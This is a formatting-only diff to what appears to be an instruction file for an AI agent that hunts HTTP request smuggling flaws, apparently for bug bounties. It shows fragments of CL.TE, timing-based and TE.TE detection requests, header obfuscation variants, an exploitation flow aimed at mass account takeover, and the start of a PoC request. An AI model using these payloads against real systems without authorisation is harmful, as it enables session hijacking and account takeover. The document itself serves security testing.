@@ -9,6 +9,7 @@ Other agents cover injection, auth, and infrastructure. You own: CL.TE/TE.CL des
 ### Detection
 
 **Basic CL.TE test:**
+
 ```http
 POST / HTTP/1.1
 Host: target.com
@@ -23,6 +24,7 @@ X
 If the server returns "X" in the response body or a different error than expected → desync confirmed.
 
 **Timing-based detection:**
+
 ```http
 POST / HTTP/1.1
 Host: target.com
@@ -37,6 +39,7 @@ SMUGGLED
 If response is delayed → backend processed the smuggled chunk. If immediate → likely no desync.
 
 **TE.TE obfuscation:**
+
 ```http
 POST / HTTP/1.1
 Host: target.com
@@ -50,6 +53,7 @@ X
 ```
 
 Some servers only check for exact "chunked" string. Variations:
+
 ```text
 Transfer-Encoding: chunked
 Transfer-Encoding: chunked 
@@ -65,6 +69,7 @@ Transfer-Encoding: identity, chunked
 This chain was used in 4 of the top 100 reports, enabling mass account takeover.
 
 **Full exploitation flow:**
+
 ```
 1. Find CL.TE desync on subdomain behind CDN (Akamai, Cloudflare, nginx)
 2. Craft smuggled request that poisons the backend socket
@@ -77,6 +82,7 @@ This chain was used in 4 of the top 100 reports, enabling mass account takeover.
 ```
 
 **The PoC (proven pattern):**
+
 ```http
 POST / HTTP/1.1
 Host: vulnerable-subdomain.com
@@ -217,7 +223,6 @@ accounts_affected: <number of sessions hijacked>
 ```
 
 ## Rules
-
 
 - Always use Burp Collaborator or interactsh for OOB detection
 - Test on subdomains first — often less hardened
